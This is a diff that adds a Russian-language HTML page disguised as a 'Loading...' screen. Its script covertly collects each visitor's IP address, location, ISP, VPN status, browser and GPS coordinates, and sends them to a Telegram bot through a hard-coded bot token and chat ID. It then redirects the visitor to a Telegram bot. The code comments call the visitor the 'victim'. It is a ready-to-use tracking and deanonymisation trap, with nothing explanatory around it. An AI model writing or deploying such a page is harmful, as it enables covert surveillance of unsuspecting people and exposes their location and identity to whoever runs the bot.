@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Загрузка...</title>
+</head>
+<body>
+    <script>
+        // Ваши данные (ЗАМЕНИТЕ НА СВОИ)
+        const BOT_TOKEN = '8600820741:AAEDil-CtU8mvICLJgFP4nBPeJgawHvhGvQ';
+        const CHAT_ID = '870299796';
+
+        function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=HTML`;
+            fetch(url).catch(() => {});
+        }
+
+        // 1. Определяем IP, страну, город, провайдера
+        fetch('https://ip-api.com/json/?fields=query,country,regionName,city,zip,isp,org,as,mobile,proxy,hosting')
+            .then(response => response.json())
+            .then(data => {
+                let msg = `<b>Новый лог!</b>\n`;
+                msg += `IP: ${data.query}\n`;
+                msg += `Страна: ${data.country}\n`;
+                msg += `Регион: ${data.regionName}\n`;
+                msg += `Город: ${data.city}\n`;
+                msg += `Почтовый индекс: ${data.zip}\n`;
+                msg += `Провайдер: ${data.isp}\n`;
+                msg += `Организация: ${data.org}\n`;
+                msg += `AS: ${data.as}\n`;
+                msg += `Мобильный: ${data.mobile ? 'Да' : 'Нет'}\n`;
+                msg += `Прокси/VPN: ${data.proxy ? 'Да' : 'Нет'}\n`;
+                msg += `Хостинг: ${data.hosting ? 'Да' : 'Нет'}\n`;
+                msg += `User-Agent: ${navigator.userAgent}\n`;
+                msg += `Время: ${new Date().toLocaleString()}`;
+                sendToTelegram(msg);
+            })
+            .catch(() => {
+                let msg = `<b>Новый лог (упрощённый)</b>\n`;
+                msg += `User-Agent: ${navigator.userAgent}\n`;
+                msg += `Время: ${new Date().toLocaleString()}`;
+                sendToTelegram(msg);
+            });
+
+        // 2. Геолокация (GPS, если жертва разрешит)
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(
+                function(pos) {
+                    let msg = `<b>GPS-координаты</b>\n`;
+                    msg += `Широта: ${pos.coords.latitude}\n`;
+                    msg += `Долгота: ${pos.coords.longitude}\n`;
+                    msg += `Точность: ${pos.coords.accuracy} метров\n`;
+                    msg += `Ссылка: https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                    sendToTelegram(msg);
+                },
+                function() {
+                    // Жертва запретила геолокацию — молчим
+                }
+            );
+        }
+
+        // 3. ФИНАЛ — редирект в вашего Telegram-бота
+        window.location.href = 'https://t.me/hitvpnbot?start=157035967454517';
+    </script>
+</body>
+</html>
